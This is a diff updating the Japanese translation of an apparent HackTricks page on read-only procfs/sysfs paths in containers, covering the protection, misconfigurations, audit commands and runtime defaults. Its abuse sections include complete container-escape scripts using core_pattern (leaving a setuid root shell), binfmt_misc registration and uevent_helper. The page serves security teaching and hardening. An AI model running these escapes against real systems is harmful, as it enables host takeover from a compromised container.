@@ -1,50 +1,57 @@
-# 読み取り専用のシステムパス
+# <span class="translation-source-anchor" id="read-only-system-paths"></span>読み取り専用のシステムパス
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-読み取り専用のシステムパスは、masked paths とは別の保護機能です。パスを完全に隠すのではなく、runtime はパスを公開したまま、読み取り専用でマウントします。これは、読み取りは許容または運用上必要である一方、書き込みは危険すぎる、選択された procfs および sysfs の場所で一般的に使用されます。
+読み取り専用のシステムパスは、マスクされたパスとは別の保護機能です。パスを完全に隠すのではなく、ランタイムはパスを公開しつつ、読み取り専用でマウントします。これは、読み取りアクセスは許容できる、あるいは運用上必要でも、書き込みは危険すぎる場合がある、procfsやsysfsの特定の場所で一般的です。
 
-目的は明確です。多くの kernel インターフェースは、書き込み可能になると、はるかに危険になります。読み取り専用マウントは、すべての reconnaissance の価値を取り除くわけではありませんが、侵害された workload がそのパスを通じて、基盤となる kernel に接続されたファイルを変更することを防ぎます。
+目的は明快です。多くのカーネルインターフェースは、書き込み可能になると危険性が大きく高まります。読み取り専用マウントですべての偵察価値がなくなるわけではありませんが、侵害されたワークロードがそのパスを通じて、カーネルに関わるファイルを改変するのを防ぎます。
 
-## 操作
+## <span class="translation-source-anchor" id="操作"></span><span class="translation-source-anchor" id="operation"></span>動作
 
-runtime は、proc/sys view の一部を読み取り専用として設定することがよくあります。runtime と host によって異なりますが、次のようなパスが含まれる場合があります。
+ランタイムは、proc/sysビューの一部を読み取り専用に設定することがよくあります。ランタイムやホストによって異なりますが、次のようなパスが含まれる場合があります。
 
 - `/proc/sys`
 - `/proc/sysrq-trigger`
 - `/proc/irq`
 - `/proc/bus`
 
-実際のリストは異なりますが、モデルは同じです。必要な場所では可視性を許可し、デフォルトでは変更を拒否します。<sup>[[1]](#references)</sup>
+実際の一覧は異なりますが、仕組みは同じです。必要な箇所は見えるようにし、デフォルトでは変更を禁止します。<sup>[[1]](#references)</sup>
 
-## Lab
+## <span class="translation-source-anchor" id="lab"></span>実習
 
-Docker で宣言された読み取り専用パスのリストを確認します。
+Dockerで宣言された読み取り専用パスの一覧を確認します。
+
 ```bash
 docker inspect <container> | jq '.[0].HostConfig.ReadonlyPaths'
 ```
-コンテナ内からマウントされた proc/sys ビューを確認します：
+
+コンテナ内からマウントされたproc/sysビューを確認します。
+
 ```bash
 mount | grep -E '/proc|/sys'
 find /proc/sys -maxdepth 2 -writable 2>/dev/null | head
 find /sys -maxdepth 3 -writable 2>/dev/null | head
 ```
-## Security Impact
 
-Read-only system paths は、host に影響を与える悪用の大きな分類を狭めます。攻撃者が procfs や sysfs を検査できる場合でも、そこへ書き込めなければ、kernel tunables、crash handlers、module-loading helpers、その他の control interfaces に関わる多くの直接的な変更経路が排除されます。exposure がなくなるわけではありませんが、information disclosure から host influence へ移行することはより困難になります。
+## <span class="translation-source-anchor" id="security-impact"></span>セキュリティへの影響
 
-## Misconfigurations
+読み取り専用のシステムパスは、ホストに影響を及ぼすさまざまな不正利用の余地を狭めます。攻撃者がprocfsやsysfsを調べられる場合でも、そこへの書き込みができなければ、カーネルのチューナブル設定、クラッシュハンドラー、モジュール読み込み用ヘルパー、その他の制御インターフェースを直接変更する経路の多くが使えなくなります。情報が露出する可能性は残りますが、情報開示からホストへの影響に至るまでのハードルは高くなります。
 
-主な誤りは、sensitive paths の mask を解除したり read-write で remount したりすること、host の proc/sys content を writable bind mounts で直接公開すること、またはより安全な runtime defaults を事実上 bypass する privileged modes を使用することです。Kubernetes では、`procMount: Unmasked` と privileged workloads が、より弱い proc protection と併用されることがよくあります。<sup>[[2]](#references)</sup> もう1つの一般的な運用上の誤りは、runtime が通常これらの paths を read-only で mount しているため、すべての workloads がその default を引き継いでいると思い込むことです。
+## <span class="translation-source-anchor" id="misconfigurations"></span>設定ミス
 
-## Abuse
+主な誤りとしては、機密性の高いパスのマスクを解除したり、読み書き可能で再マウントしたりすること、書き込み可能なバインドマウントでホストのproc/sysの内容を直接公開すること、あるいは、より安全なランタイムのデフォルト設定を実質的に回避する特権モードを使用することが挙げられます。Kubernetesでは、`procMount: Unmasked`と特権ワークロードは、procの保護が弱い設定と併用されることがよくあります。<sup>[[2]](#references)</sup> もう一つよくある運用上の誤りは、ランタイムが通常これらのパスを読み取り専用で マウントするため、すべてのワークロードがそのデフォルト設定を引き継いでいると思い込むことです。
 
-protection が弱い場合は、まず writable な proc/sys entries を探します：
+## <span class="translation-source-anchor" id="abuse"></span>悪用
+
+保護が不十分な場合は、まず書き込み可能なproc/sysエントリーを探します。
+
 ```bash
 find /proc/sys -maxdepth 3 -writable 2>/dev/null | head -n 50   # Find writable kernel tunables reachable from the container
 find /sys -maxdepth 4 -writable 2>/dev/null | head -n 50        # Find writable sysfs entries that may affect host devices or kernel state
 ```
-書き込み可能なエントリが存在する場合、価値の高い追加調査経路には以下が含まれます：
+
+書き込み可能なエントリーがある場合、優先して確認すべきパスは次のとおりです。
+
 ```bash
 cat /proc/sys/kernel/core_pattern 2>/dev/null        # Crash handler path; writable access can lead to host code execution after a crash
 cat /proc/sys/kernel/modprobe 2>/dev/null            # Kernel module helper path; useful to evaluate helper-path abuse opportunities
@@ -52,20 +59,22 @@ cat /proc/sys/fs/binfmt_misc/status 2>/dev/null      # Whether binfmt_misc is ac
 cat /proc/sys/vm/panic_on_oom 2>/dev/null            # Global OOM handling; useful for evaluating host-wide denial-of-service conditions
 cat /sys/kernel/uevent_helper 2>/dev/null            # Helper executed for kernel uevents; writable access can become host code execution
 ```
-これらのコマンドから判明すること:
 
-- `/proc/sys` 配下の Writable なエントリは、container が単に inspect できるだけでなく、host の kernel behavior を変更できることを示す場合が多い。
-- `core_pattern` は特に重要です。Writable な host-facing value は、pipe handler を設定した後に process を crash させることで、host code-execution path に変えられます。
-- `modprobe` は、module-loading 関連の flow で kernel が使用する helper を示します。Writable な場合、classic な high-value target です。
-- `binfmt_misc` は、custom interpreter の registration が可能かどうかを示します。registration が Writable であれば、単なる information leak ではなく execution primitive になり得ます。
-- `panic_on_oom` は host-wide な kernel decision を制御するため、resource exhaustion を host denial of service に変える可能性があります。
-- `uevent_helper` は、Writable な sysfs helper path によって host-context execution が発生する、最も分かりやすい例の一つです。
+これらのコマンドで明らかになること：
 
-興味深い findings には、本来 read-only であるべき Writable な host-facing proc knobs や sysfs entries が含まれます。その時点で、workload は制限された container view から、意味のある kernel influence へと移行しています。
+- `/proc/sys`以下の書き込み可能なエントリーは、コンテナが単に調査するだけでなく、ホストのカーネル動作を変更できることを意味する場合がよくあります。
+- `core_pattern`は特に重要です。ホスト側から参照されるこの値が書き込み可能だと、パイプハンドラーを設定した後にプロセスをクラッシュさせることで、ホスト上でコードを実行する経路に悪用される可能性があります。
+- `modprobe`からは、モジュール読み込み関連の処理でカーネルが使用するヘルパーが分かります。書き込み可能な場合、これは古典的な高価値の標的です。
+- `binfmt_misc`は、カスタムインタープリターを登録できるかどうかを示します。登録先が書き込み可能であれば、単なる情報漏えいではなく、コード実行の足掛かりになり得ます。
+- `panic_on_oom`はホスト全体に関わるカーネルの判断を制御するため、リソース枯渇をホストのサービス拒否につなげるおそれがあります。
+- `uevent_helper`は、書き込み可能なsysfsヘルパーパスがホストのコンテキストでのコード実行につながる、最も分かりやすい例の一つです。
 
-### Full Example: `core_pattern` Host Escape
+注目すべき所見には、本来読み取り専用であるべきホスト側に影響するprocの設定項目やsysfsエントリーが書き込み可能になっているケースがあります。この時点で、ワークロードは制限されたコンテナー内の状態から、カーネルに実質的な影響を及ぼせる状態へと移行しています。
 
-`/proc/sys/kernel/core_pattern` が container 内から Writable で、かつ host kernel view を指している場合、crash 後に payload を execute するために abuse できます:
+### <span class="translation-source-anchor" id="full-example-core_pattern-host-escape"></span>完全な例：`core_pattern`によるホスト脱出
+
+コンテナー内から`/proc/sys/kernel/core_pattern`に書き込み可能で、その参照先がホストのカーネルビューである場合、クラッシュ後にペイロードを実行するよう悪用できます。
+
 ```bash
 [ -w /proc/sys/kernel/core_pattern ] || exit 1
 overlay=$(mount | sed -n 's/.*upperdir=\([^,]*\).*/\1/p' | head -n1)
@@ -78,20 +87,22 @@ chmod +x /shell.sh
 echo "|$overlay/shell.sh" > /proc/sys/kernel/core_pattern
 cat <<'EOF' > /tmp/crash.c
 int main(void) {
-char buf[1];
-for (int i = 0; i < 100; i++) buf[i] = 1;
-return 0;
+  char buf[1];
+  for (int i = 0; i < 100; i++) buf[i] = 1;
+  return 0;
 }
 EOF
 gcc /tmp/crash.c -o /tmp/crash
 /tmp/crash
 ls -l /tmp/rootsh
 ```
-パスが実際に host kernel に到達する場合、payload は host 上で実行され、setuid shell を残します。
 
-### 完全な例: `binfmt_misc` の登録
+そのパスが実際にホストのカーネルに到達するなら、ペイロードはホスト上で実行され、setuidシェルを残します。
 
-`/proc/sys/fs/binfmt_misc/register` が書き込み可能な場合、対応するファイルが実行されると、カスタム interpreter の登録によって code execution が発生する可能性があります。
+### <span class="translation-source-anchor" id="完全な例-binfmt_misc-の登録"></span><span class="translation-source-anchor" id="full-example-binfmt_misc-registration"></span>完全な例：`binfmt_misc`の登録
+
+`/proc/sys/fs/binfmt_misc/register`に書き込み可能であれば、カスタムインタープリターを登録し、該当するファイルの実行時にコードを実行させることができます。
+
 ```bash
 mount | grep binfmt_misc || mount -t binfmt_misc binfmt_misc /proc/sys/fs/binfmt_misc
 cat <<'EOF' > /tmp/h
@@ -105,11 +116,13 @@ chmod +x /tmp/test.ht
 /tmp/test.ht
 cat /tmp/binfmt.out
 ```
-ホストに公開された書き込み可能な `binfmt_misc` では、結果としてカーネルが起動する interpreter path で code execution が発生します。
 
-### 完全な例: `uevent_helper`
+ホスト側に影響する書き込み可能な`binfmt_misc`では、カーネルが起動するインタープリター経由でコードが実行されます。
 
-`/sys/kernel/uevent_helper` が書き込み可能な場合、対応する event がトリガーされると、カーネルは host-path helper を呼び出す可能性があります。
+### <span class="translation-source-anchor" id="完全な例-uevent_helper"></span><span class="translation-source-anchor" id="full-example-uevent_helper"></span>完全な例：`uevent_helper`
+
+`/sys/kernel/uevent_helper`に書き込み可能であれば、該当するイベントが発生したときに、カーネルがホスト上のパスにあるヘルパーを呼び出す可能性があります。
+
 ```bash
 cat <<'EOF' > /tmp/evil-helper
 #!/bin/sh
@@ -121,37 +134,40 @@ echo "$overlay/tmp/evil-helper" > /sys/kernel/uevent_helper
 echo change > /sys/class/mem/null/uevent
 cat /tmp/uevent.out
 ```
-これが非常に危険な理由は、helper path が安全なコンテナ専用コンテキストではなく、ホストのファイルシステムの観点から解決されるためです。
 
-## Checks
+これが非常に危険なのは、安全なコンテナー内だけのコンテキストではなく、ホストのファイルシステムの視点からヘルパーのパスが解決されるためです。
 
-これらのチェックでは、想定どおり procfs/sysfs の公開が read-only になっているか、またワークロードが依然として機密性の高いカーネルインターフェースを変更できるかどうかを確認します。
+## <span class="translation-source-anchor" id="checks"></span>確認項目
+
+これらのチェックでは、想定どおりprocfs/sysfsが読み取り専用で公開されているか、またワークロードが機密性の高いカーネルインターフェースを変更できる状態にあるかを確認します。
+
 ```bash
 docker inspect <container> | jq '.[0].HostConfig.ReadonlyPaths'   # Runtime-declared read-only paths
 mount | grep -E '/proc|/sys'                                      # Actual mount options
 find /proc/sys -maxdepth 2 -writable 2>/dev/null | head           # Writable procfs tunables
 find /sys -maxdepth 3 -writable 2>/dev/null | head                # Writable sysfs paths
 ```
-ここで重要な点：
 
-- 通常の hardened workload では、書き込み可能な proc/sys エントリはごく少数であるべきです。
-- 書き込み可能な `/proc/sys` パスは、通常の read access よりも重要な場合があります。
-- runtime があるパスを read-only と報告しているにもかかわらず、実際には書き込み可能な場合は、mount propagation、bind mounts、privilege 設定を慎重に確認してください。
+注目すべき点：
 
-## Runtime Defaults
+- 通常、適切に強化されたワークロードでは、書き込み可能なproc/sysエントリーはごくわずかであるべきです。
+- 書き込み可能な`/proc/sys`のパスは、通常の読み取りアクセスよりも重大な場合がよくあります。
+- ランタイム上ではパスが読み取り専用とされているのに、実際には書き込み可能な場合は、マウントの伝播、バインドマウント、権限設定を慎重に確認してください。
 
-| Runtime / platform | Default state | Default behavior | Common manual weakening |
+## <span class="translation-source-anchor" id="runtime-defaults"></span>実行時のデフォルト設定
+
+| ランタイム／プラットフォーム | デフォルトの状態 | デフォルトの動作 | よくある手動での弱体化 |
 | --- | --- | --- | --- |
-| Docker Engine | デフォルトで有効 | Docker は機密性の高い proc エントリに対して、デフォルトの read-only パスリストを定義します | host proc/sys mounts の公開、`--privileged` |
-| Podman | デフォルトで有効 | Podman は明示的に緩和されない限り、デフォルトの read-only パスを適用します | `--security-opt unmask=ALL`、広範な host mounts、`--privileged` |
-| Kubernetes | runtime defaults を継承 | Pod 設定または host mounts によって弱められない限り、基盤となる runtime の read-only パスモデルを使用します | `procMount: Unmasked`、privileged workloads、書き込み可能な host proc/sys mounts |
-| containerd / CRI-O under Kubernetes | Runtime default | 通常は OCI/runtime defaults に依存します | Kubernetes の行と同じ。runtime の直接的な設定変更によって、この動作を弱めることができます |
+| Docker Engine | デフォルトで有効 | Docker は、機密性の高い proc エントリに対するデフォルトの読み取り専用パス一覧を定義しています | ホストの proc/sys マウントを公開する、`--privileged` |
+| Podman | デフォルトで有効 | Podman は、明示的に緩和しない限りデフォルトの読み取り専用パスを適用します | `--security-opt unmask=ALL`、広範なホストマウント、`--privileged` |
+| Kubernetes | ランタイムのデフォルトを継承 | Pod の設定やホストマウントによって弱められない限り、基盤となるランタイムの読み取り専用パスモデルを使用します | `procMount: Unmasked`、特権ワークロード、書き込み可能なホストの proc/sys マウント |
+| Kubernetes 上の containerd / CRI-O | ランタイムのデフォルト | 通常は OCI／ランタイムのデフォルトに依存します | Kubernetes の行と同様。ランタイムを直接設定変更すると、この動作が弱まる可能性があります |
 
-重要な点は、read-only の system paths は通常 runtime default として存在しますが、privileged modes や host bind mounts によって簡単に無効化できることです。
+重要なのは、読み取り専用のシステムパスは通常ランタイムのデフォルトとして設定されていますが、特権モードやホストのバインドマウントによって簡単に無効化されるという点です。
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [OCI Runtime Specification: Linux Container Configuration (maskedPaths / readonlyPaths)](https://github.com/opencontainers/runtime-spec/blob/main/config-linux.md)
-- [2] [Kubernetes API Reference: Pod v1 (SecurityContext.procMount)](https://kubernetes.io/docs/reference/kubernetes-api/workload-resources/pod-v1/)
+- [1] [OCIランタイム仕様：Linuxコンテナ設定（maskedPaths / readonlyPaths）](https://github.com/opencontainers/runtime-spec/blob/main/config-linux.md)
+- [2] [Kubernetes API リファレンス: Pod v1 (SecurityContext.procMount)](https://kubernetes.io/docs/reference/kubernetes-api/workload-resources/pod-v1/)
 
 {{#include ../../../../banners/hacktricks-training.md}}
